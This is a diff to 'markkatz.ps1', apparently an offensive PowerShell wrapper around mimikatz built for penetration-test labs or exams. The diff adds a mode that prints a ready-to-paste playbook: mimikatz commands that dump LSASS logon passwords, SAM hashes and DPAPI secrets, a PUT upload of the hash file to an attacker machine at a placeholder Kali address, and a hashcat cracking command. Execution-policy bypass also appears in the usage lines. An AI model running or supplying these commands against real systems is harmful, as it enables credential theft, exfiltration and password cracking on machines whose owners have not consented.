@@ -13,6 +13,7 @@
         powershell -ep bypass -f markkatz.ps1 -Module lsass -Json out.json
         powershell -ep bypass -f markkatz.ps1 -Auto              # non-interactive, runs everything
         powershell -ep bypass -f markkatz.ps1 -Auto -Wordlist rockyou.txt   # also auto-crack via hashcat
+        powershell -ep bypass -f markkatz.ps1 -Man                         # print the manual mimikatz commands, run nothing
 #>
 
 [CmdletBinding()]
@@ -22,6 +23,7 @@ param(
     [string]$Module = "",
     [switch]$Wizard,
     [switch]$Auto,
+    [switch]$Man,
     [switch]$Exam,
     [switch]$NoColor,
     [switch]$SkipChecks,
@@ -105,6 +107,32 @@ if (-not $MimikatzPath -or -not (Test-Path $MimikatzPath)) {
     exit 1
 }
 Write-Host (DIM "  engine: $MimikatzPath")
+
+# =============================================================== -Man MODE ====
+# Print the literal mimikatz command and run nothing -- no registry reads,
+# no privilege::debug, nothing touched. For exam documentation, learning the
+# manual technique, or a machine where the wrapper itself won't run.
+if ($Man) {
+    $hashBase = if ($HashFile) { $HashFile } else { "markkatz_hashes.txt" }
+    Section "Manual Playbook (copy/paste -- nothing has been run)"
+    Write-Host ""
+    Write-Host (CYN "-- Credential dumping -- needs local admin, run FROM an elevated prompt --")
+    Write-Host "  $MimikatzPath `"privilege::debug`" `"sekurlsa::logonpasswords`" `"lsadump::sam`" `"sekurlsa::dpapi`" `"exit`""
+    Write-Host (DIM "  'Access is denied' / RtlAdjustPrivilege errors mean you are not local admin yet.")
+    Write-Host ""
+    Write-Host (CYN "-- Transfer any NTLM hashes off-target, hashcat is almost never on a Windows box --")
+    if ($UploadUrl) {
+        Write-Host "  iwr -Method Put -InFile $hashBase -Uri $UploadUrl/$hashBase"
+    } else {
+        Write-Host "  iwr -Method Put -InFile $hashBase -Uri http://<kali-ip>:8000/upload/$hashBase"
+    }
+    Write-Host ""
+    Write-Host (CYN "-- Crack on your attacker box --")
+    Write-Host "  hashcat -m 1000 $hashBase /usr/share/wordlists/rockyou.txt --potfile-path katz.pot --quiet"
+    Write-Host ""
+    Write-Host (DIM "  markkatz -Man done. Nothing was executed.")
+    exit 0
+}
 
 # ============================================================== ENV CHECKS ====
 # These three catch the failure modes that otherwise look identical to "no
